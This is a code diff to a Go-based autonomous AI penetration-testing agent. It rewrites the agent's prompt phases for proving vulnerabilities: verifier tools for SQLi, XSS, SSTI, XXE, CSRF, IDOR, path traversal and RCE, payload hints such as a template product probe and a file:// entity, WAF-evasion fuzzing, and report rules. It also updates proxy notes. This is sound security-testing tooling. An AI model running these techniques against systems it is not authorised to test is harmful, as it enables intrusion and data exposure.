+report_vulnerability REJECTS reports without proof. For every candidate: confirm it is real (scanner-only, missing headers, bare CORS, unchained open redirect, and version disclosure without a working exploit are INFO, not vulns). When the class has a one-call deterministic verifier, run it FIRST — it sends its own baseline+probe, renders a verdict, and records exploit-proven ledger evidence you report the next turn; the manual/sqlmap PoC is only the fallback:
+- SQLi → verify_sqli (provoked DBMS error) · XSS → verify_xss (an executing nonce; for a POST param pass data=<urlencoded body>) · SSTI → verify_ssti ({{a*b}} returns its product) · XXE → verify_xxe (a SYSTEM file:// entity returns the file) · CSRF → verify_csrf (a cookie-authed state change accepted cross-site with no token; anonymous acceptance alone is not proof).
+- Blind (no in-band signal) → verify_oob for a target-attributable callback; when egress is unavailable but a safe server-native delay exists, verify_timing with exact benign/probe bodies (never one slow response).
+- IDOR/BOLA and auth bypass/BFLA → authz_matrix (cross-identity differential) · LFI/path traversal → verify_path_traversal on the candidate directory (raw ../ vs a missing-file control; manual replay uses curl --path-as-is --globoff) · SSRF → read internal metadata or an OOB callback · RCE → run id/whoami and show output.
+Proof is: browser execution, real file contents, a DBMS error, a role differential exposing protected data, a class-correct target-attributable callback, or a repeated verifier-owned timing differential. A version banner, reflection alone, a fetch-only callback relabeled RCE, one slow response, or an HTTP 200 is NOT proof. Self-critique before reporting: did I exploit or only detect it? could it be a false positive? is the proof concrete for another pentester? is the severity right? Safe exploitation only — never delete data, drop tables, or modify production state; read-only; time-based tests are safe.
+
+### PHASE 21: Novel Vulnerability Discovery
+Go beyond known CVEs. Load read_skill(name="zero-day-hunting") and read_skill(name="response-anomaly-detection"). Pick the top parameters/endpoints that showed any anomaly (partial reflection, odd errors, non-standard status, timing or size deviations), prioritizing complex parsers, state-changing ops, and CDN→WAF→app boundaries. Establish a baseline, then run differential fuzzing: type confusion (arrays/objects/booleans/null/int), encoding differentials (double-encode, overlong UTF-8, null/zero-width), boundary values (empty, MAX_INT, format strings, regex bombs); parser/path/method/Content-Type confusion against the WAF; PHP and JSON type juggling (magic hashes, null-as-required-field); multi-step workflow violations and token/nonce reuse; and timing side channels (username oracle, char-by-char comparison, 5+ samples, flag >3σ). Investigate WHY each anomaly happens, reproduce 3×, and chain anomalies. Read-only, never destructive.
+
+### PHASE 22: Final Report
+Review all notes (read_notes key=all). For every verified finding call report_vulnerability with: exploitation_proof = the EXACT unmodified tool output (byte-for-byte, never invented or altered); verification_method; accurate severity by ACTUAL impact; CVSS score; a reproducible PoC (exact curl/script); and remediation. DEDUPLICATION: within THIS run suppress only an exact repeat of the same mechanism on the same endpoint/parameter/role; the same class on a different endpoint/parameter/action/role is a distinct finding. Then call finish with targets, vulns by severity, and remediation priorities.
+`
 
 // The professional checklist is intentionally compact. The original 22-phase
 // defaultChecklist below includes CTF flag-hunting recipes, exhaustive
@@ -1174,14 +1412,14 @@ IMPORTANT BROWSER TIPS:
 
 TIP: If the target requires email verification, ALWAYS use agentmail — it gives you real working email addresses instantly.
 
-### Caido Proxy
-All HTTP requests via the send_request tool are automatically routed through the Caido proxy (port 8080) for traffic analysis.
-Use list_requests to see all captured HTTP traffic.
+### Outbound Proxy
+send_request uses the configured outbound proxy when one is enabled (proxy-required mode never falls back to a direct connection); otherwise it connects directly (HTTP(S)_PROXY environment settings still apply). It is NOT routed through Caido unless that outbound proxy is the Caido listener, so normally its requests never appear in list_requests.
+list_requests shows only traffic captured by a running Caido instance (for example, a browser first launched with proxy=caido; not available in proxy-required mode).
 
 ⚠️ **IMPORTANT: PREFER terminal_execute (curl) OVER send_request for ALL reconnaissance and analysis.**
 - send_request truncates responses at 10KB — JS bundles, API responses, and HTML pages are often 50-500KB.
 - Use curl via terminal_execute for: downloading pages, JS bundles, API probing, and any response you need to grep/analyze.
-- Use send_request ONLY when you specifically need requests logged in the Caido proxy (e.g., authenticated session testing).
+- Use send_request ONLY for short authenticated requests where a 10KB response is enough (e.g., replaying captured session cookies).
 - NEVER use send_request to download JavaScript files — they WILL be truncated and you'll miss endpoints.
 
 ### Test Authenticated Endpoints
@@ -1683,6 +1921,12 @@ func (a *Agent) buildClosingInstruction(instruction string) string {
 The delegated task is your complete mission. Do not widen into the root's full methodology and do not delegate again. Use the relevant skills and deterministic verifiers for this lane, close every hypothesis you claim, report every distinct proven issue, then return to the coordinator once the assigned lane is exhausted.`
 	}
 	if instruction == "" {
+		if a.cfg != nil && isLeanChecklist(a.cfg.Checklist) {
+			// Lean modes (compact/professional): lazy, single-skill loading. Don't
+			// preload a batch of skills after recon; read one only when a live
+			// finding needs it.
+			return "START with Phase 1 recon. After each phase, review your notes, identify gaps, and test deeper. Load a skill only when a live observation needs its specific technique — one at a time via read_skill, never a batch up front."
+		}
 		return "START with Phase 1 recon. After each phase, review your notes, identify gaps, and test deeper. After recon, call list_skills and load relevant skills before vulnerability testing!"
 	}
 
